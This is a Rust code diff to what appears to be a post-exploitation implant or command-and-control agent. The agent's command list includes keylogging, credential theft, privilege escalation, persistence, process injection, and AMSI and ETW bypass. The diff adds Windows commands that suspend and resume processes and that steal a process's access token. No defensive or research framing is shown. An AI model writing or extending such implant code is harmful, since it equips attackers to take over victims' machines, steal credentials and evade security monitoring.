@@ -32,6 +32,7 @@ pub fn capabilities() -> Vec<&'static str> {
         "ping", "tunnel", "p2p", "bof", "ext", "inject", "creds", "token",
         "privesc", "persist", "unpersist", "persist.list", "persist.verify",
         "persist.migrate", "persist.health", "update", "registry", "screenshot",
+        "process.suspend", "process.resume", "process.token",
         "clipboard", "keylog", "keylog.file", "triage", "find", "netinfo",
         "session.open", "session.input", "session.close", "vpn", "scan",
         "resolve", "env", "touch", "evade.report", "evade.posture",
@@ -899,6 +900,22 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
             let thread = args.u64_or("thread", 0) as u32;
             let payload = args.str_or("payload", "");
             attested_answer(ctx, crate::migrate::apc(thread, payload.as_bytes()).map(|r| (r.text(), vec![])))
+        },
+        // ---- process manipulation -------------------------------------------
+        #[cfg(windows)]
+        "process.suspend" => {
+            let pid = args.u64_or("pid", 0) as u32;
+            attested_answer(ctx, crate::proc::suspend(pid).map(|s| (s, vec![])))
+        },
+        #[cfg(windows)]
+        "process.resume" => {
+            let pid = args.u64_or("pid", 0) as u32;
+            attested_answer(ctx, crate::proc::resume(pid).map(|s| (s, vec![])))
+        },
+        #[cfg(windows)]
+        "process.token" => {
+            let pid = args.u64_or("pid", 0) as u32;
+            attested_answer(ctx, crate::proc::steal_token(pid).map(|s| (s, vec![])))
         },
         "evasion.amsi" => attested_answer(ctx, crate::evasion::amsi_bypass().map(|s| (s, vec![]))),
         "evasion.etw" => attested_answer(ctx, crate::evasion::etw_bypass().map(|s| (s, vec![]))),
